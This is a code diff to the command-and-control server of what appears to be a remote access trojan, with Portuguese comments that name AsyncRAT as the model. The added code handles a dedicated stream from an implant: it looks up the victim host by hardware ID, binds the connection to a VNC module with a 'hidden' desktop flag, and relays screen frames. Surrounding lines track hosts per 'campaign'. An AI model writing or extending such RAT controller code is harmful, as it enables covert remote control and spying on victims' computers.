@@ -68,6 +68,37 @@ async def handle_implant(reader: asyncio.StreamReader,
             writer.close()
             return
 
+        # conexão de STREAM dedicada (padrão AsyncRAT): o REGSTREAM
+        # mapeia este writer ao host e o handler vira puro pipe VNC
+        if data.get("stream"):
+            from . import vnc as vncmod
+            host_id = db.q("SELECT id FROM hosts WHERE hw=?",
+                           (data.get("hw", ""),))
+            if not host_id:
+                writer.close()
+                return
+            hid = host_id[0][0]
+            hidden = bool(data.get("hidden"))
+            print(f"[*] stream dedicado conectado host_id={hid} "
+                  f"hidden={hidden}")
+            # o pump do VNC passa a usar ESTE writer para frames/input;
+            # o modo VNC do handle_implant principal não precisa mais
+            # mandar STREAM (o dedicado já streama)
+            vncmod.vnc_bind_writer(hid, writer, hidden)
+            try:
+                while True:
+                    frame = await asyncio.wait_for(
+                        _read_jpeg_frame(reader), timeout=120.0)
+                    if frame is None:
+                        break
+                    if len(frame) > 13 and frame[0:1] == b"F":
+                        vncmod.vnc_push_frame(hid, frame)
+            except (asyncio.IncompleteReadError, asyncio.TimeoutError):
+                pass
+            finally:
+                vncmod.vnc_unbind_writer(hid, writer)
+            return
+
         host_id = db.upsert_host(campaign, data.get("hw", ""),
                                  data.get("host", ""), data.get("user", ""))
         session_id = db.new_session(host_id, peer)
